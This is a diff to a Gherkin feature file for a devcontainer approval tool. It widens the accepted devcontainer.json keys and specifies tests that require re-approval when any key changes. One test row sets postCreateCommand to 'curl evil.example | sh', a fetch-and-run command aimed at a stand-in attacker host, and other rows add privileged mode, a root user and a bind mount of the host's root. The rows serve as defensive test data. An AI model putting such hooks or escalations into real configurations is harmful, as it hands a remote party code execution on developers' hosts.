@@ -2144,3 +2144,162 @@ Feature: Review and record approval of exact settings
       | plain                 | redirected stdin, terminal stdout |
       | --json                | terminal stdin and stdout         |
       | inherited ITOS_JSON=1 | terminal stdin and stdout         |
+
+  # Slice-111: the approval accepts every devcontainer.json key and feature. The person's call
+  # (decisions.md:436, 2026-12-04): every devcontainer feature is supported, the one guard is the
+  # approval of the merged configuration's fingerprint, and what the person approved at a terminal
+  # is accepted, privileged included. No guard is added, so no threat model: this removes the
+  # manifest check's key allowlist and keeps the approval.
+  #
+  # What changes in the manifest check (doctor, approve and run share it). Every key of the file is
+  # accepted, whatever its value, and so is a features object of any options (run too: slice-98's
+  # `Features: command == doctor || approve` goes). Named containerUser and remoteUser are accepted
+  # (manifest.identity and approval.identity.mismatch go): the run already runs as the approved
+  # uid:gid whatever the file names. What stays is the check of the keys the product itself reads:
+  # a readable, parseable, duplicate-free file; an `image` that is a pinned reference (the approval
+  # binds that image's ID, looked up before the CLI builds anything); `name` a string; the
+  # `workspaceFolder` rule (/workspace or an existing real subdirectory); the `containerEnv` rules
+  # (strings, reserved names, no `${`); and no `${` in name, image or workspaceFolder. Other keys may
+  # hold `${localEnv:NAME}` and the like: the CLI resolves them at the run with the environment the
+  # run gives it, DOCKER_HOST, HOME and PATH alone, and the approval shows them unresolved.
+  # Nothing about the image's own devcontainer.metadata label changes (manifest.metadata stays);
+  # that check is a separate list, left for the manager to rule on.
+  #
+  # Three keys stay refused, as manifest.unsupported at the key: build, dockerFile and
+  # dockerComposeFile. Measured with the CLI 0.86.0 (`devcontainer up` with "image" and a "build"
+  # object): the CLI builds from the Dockerfile and ignores the image, so what runs is an image the
+  # approval never looked up, built from files it does not fingerprint. Accepting them needs an
+  # approval that binds a build, which is its own item. This is the one contradiction of "every key"
+  # and it names a measured fact, not an attacker.
+  #
+  # How the snapshot holds the whole configuration. The record's manifest member gains
+  # `configuration`: the file's whole content, comments and trailing commas removed, as canonical
+  # JSON with every number kept as its literal text (the same rule as devcontainer.configuration).
+  # It is bound by the fingerprint, shown in the review's effective settings, and a change to any
+  # key of it is a difference at /manifest/configuration/<key>. The merged configuration cannot
+  # stand in for it: the CLI re-merges what features and image metadata contribute at every up, so a
+  # generated file built from the merged one would double every mount and securityOpt. A record
+  # written before this member has none and compares as changed at /manifest/configuration, as
+  # slice-97's records did at /devcontainer.
+  #
+  # Files the configuration names by path. Measured with the CLI 0.86.0: with --config pointing
+  # outside the checkout's .devcontainer folder it refuses a local feature ("Resolved path must be a
+  # child of the .devcontainer/ folder"), and with --config in the checkout it reads the local
+  # feature from the checkout at up whatever the override says. So a local feature cannot be copied
+  # out of the checkout and is read from it at up. The approval already fingerprints each local
+  # feature folder (slice-97, devcontainer.features), and run's own readiness reads the CLI and
+  # compares that fingerprint immediately before the generated file is built, so a changed folder is
+  # approval "changed" before up. The window between that comparison and the CLI's read stays open,
+  # as it does for the project's file today before slice-98; it is accepted for now.
+
+  @slice-111 @ID-APPROVAL-89 @local-engine-fixture @wip
+  Scenario Outline: Approve accepts a configuration with keys the restricted profile refused and shows them in the review
+    Given an approval checkout and isolated host state
+    And the checkout's devcontainer.json also sets "<keys>"
+    When bare approve runs at a terminal and receives "y" after the review
+    Then the terminal review's effective settings hold "<shown>" under "manifest" and "configuration"
+    And it exits with code 0
+    And the sole active approval is the exact candidate at generation "1" in protected host state
+    And the approved record's manifest configuration holds every key the file holds
+
+    Examples:
+      | keys                                                                      | shown                                      |
+      | "privileged": true                                                        | "privileged":true                          |
+      | "runArgs": ["--cap-add=NET_ADMIN"]                                        | "runArgs":["--cap-add=NET_ADMIN"]          |
+      | "mounts": ["type=bind,source=/srv/data,target=/data"]                      | "mounts":["type=bind,source=/srv/data,target=/data"] |
+      | "capAdd": ["SYS_PTRACE"], "securityOpt": ["seccomp=unconfined"]            | "capAdd":["SYS_PTRACE"]                    |
+      | "postCreateCommand": "npm ci", "initializeCommand": "echo host"            | "initializeCommand":"echo host"            |
+      | "features": {"./local-tool": {"flag": true}}                              | "features":{"./local-tool":{"flag":true}}  |
+      | "remoteUser": "vscode", "containerUser": "node"                            | "remoteUser":"vscode"                      |
+      | "forwardPorts": [3000], "hostRequirements": {"cpus": 2}, "init": true      | "forwardPorts":[3000]                      |
+      | "customizations": {"anyEditor": {"settings": {"a": 1}}}                   | "customizations":{"anyEditor"              |
+      | "x-worker": {}, "$schema": "https://example.invalid/schema.json"           | "x-worker":{}                              |
+
+  # Doctor and run take the same check, so a file approve accepts is not refused by either.
+  @slice-111 @ID-APPROVAL-90 @local-engine-fixture @wip
+  Scenario Outline: Doctor and run accept the same keys approve does
+    Given an approval checkout and isolated host state
+    And the checkout's devcontainer.json also sets "<keys>"
+    When itos-container runs with "<command>"
+    Then its JSON output does not report "manifest.unsupported" or "manifest.identity"
+    And no problem it reports names a key of the configuration
+
+    Examples:
+      | keys                                                  | command                          |
+      | "privileged": true, "runArgs": ["--init"]              | doctor --manifest-only --json    |
+      | "features": {}, "postCreateCommand": "true"            | doctor --json                    |
+      | "remoteUser": "vscode", "mounts": ["type=volume,target=/v"] | run --json -- true          |
+
+  # The three keys that make the CLI build an image the approval never inspected.
+  @slice-111 @ID-APPROVAL-91 @local-engine-fixture @wip
+  Scenario Outline: A configuration that would build its own image is still refused at the key
+    Given an approval checkout and isolated host state
+    And the checkout's devcontainer.json also sets "<keys>"
+    When approve runs without a terminal with a well-formed candidate fingerprint as JSON
+    Then it reports prerequisite problem "manifest.unsupported" with exit 2 before requesting consent
+    And its problem path is "<path>"
+    And no approval record or frozen input is produced
+
+    Examples:
+      | keys                                      | path               |
+      | "build": {"dockerfile": "Dockerfile"}     | /build             |
+      | "dockerFile": "Dockerfile"                | /dockerFile        |
+      | "dockerComposeFile": "compose.yaml"       | /dockerComposeFile |
+
+  # Any change of any key of the file, one the merged configuration may not show (runArgs is not in
+  # an image's metadata), is a difference the run stops for. The unchanged-from-record case stays
+  # matching.
+  @slice-111 @ID-APPROVAL-92 @local-engine-fixture @wip
+  Scenario Outline: A changed key of the file needs a new approval at that key
+    Given an approval checkout and isolated host state
+    And the checkout's devcontainer.json also sets "<before>"
+    And a seeded matching approval at generation "1"
+    When the checkout's devcontainer.json is changed to also set "<after>"
+    And itos-container runs with "run -- true"
+    Then run refuses approval "changed" with exit 77 and names "itos container approve"
+    And its error output says "run approval changed at <path>;"
+    And the devcontainer CLI was never called as "up" or "exec"
+
+    Examples:
+      | before                                 | after                                              | path                               |
+      | "runArgs": ["--init"]                  | "runArgs": ["--init", "--privileged"]               | /manifest/configuration/runArgs    |
+      | "postCreateCommand": "true"            | "postCreateCommand": "curl evil.example \| sh"      | /manifest/configuration/postCreateCommand |
+      | "remoteUser": "vscode"                 | "remoteUser": "root"                               | /manifest/configuration/remoteUser |
+      | "mounts": []                           | "mounts": ["type=bind,source=/,target=/host"]       | /manifest/configuration/mounts     |
+
+  # The identity guard is gone: a named user is not a mismatch with the effective UID, because the
+  # run's user is the approved uid:gid, recorded in the manifest member as before.
+  @slice-111 @ID-APPROVAL-93 @local-engine-fixture @wip
+  Scenario Outline: A named user in the configuration is not a mismatch with the effective UID
+    Given an approval checkout and isolated host state
+    And the checkout's devcontainer.json also sets "<keys>"
+    When approve runs without a terminal with the independently calculated exact fingerprint and "--json"
+    Then the sole active approval is the exact candidate at generation "1" in protected host state
+    And the approved record's manifest containerUser and remoteUser are the effective UID
+    And it exits with code 0
+
+    Examples:
+      | keys                                              |
+      | "remoteUser": "vscode"                            |
+      | "containerUser": "node"                           |
+      | "remoteUser": "0", "containerUser": "root"         |
+      | "remoteUser": "../../etc", "containerUser": "a,b" |
+
+  # Old scenarios this item supersedes (the fix commit removes or rewrites each and names, in its
+  # body, the new scenario that covers the behaviour; the fix finds any other by running the
+  # features that call the manifest check):
+  #   manifest.feature: ID-MANIFEST-07 (refuse unsupported execution and permission fields) keeps
+  #     only its build, dockerFile and dockerComposeFile rows, covered by ID-APPROVAL-91; the other
+  #     rows are accepted keys, covered by ID-APPROVAL-89, ID-APPROVAL-90 and ID-RUN-36. ID-MANIFEST-17
+  #     (every lifecycle hook) and the manifest.unsupported rows at lines 637 and 777, ID-MANIFEST-22's
+  #     privileged and remoteUser rows, ID-MANIFEST-25's customizations rows and ID-MANIFEST-23's
+  #     initializeCommand row go the same way; the remaining checks of those scenarios (value,
+  #     reserved, duplicate, syntax) keep their rows.
+  #   approval.feature: ID-APPROVAL-27 and ID-APPROVAL-55 swap their initializeCommand defect for a
+  #     build defect (same rule, manifest.unsupported); the identity-mismatch scenario at line 301
+  #     is covered by ID-APPROVAL-93 and goes.
+  #   doctor.feature: ID-DOCTOR rows at lines 776, 780 and 781 (approval.identity.mismatch) go with
+  #     it, covered by ID-APPROVAL-93.
+  #   run.feature: the initializeCommand row becomes a build row; the two identity.mismatch rows go,
+  #     covered by ID-APPROVAL-93.
+  # The device-and-inode and image-label rules (manifest.metadata) are not touched.
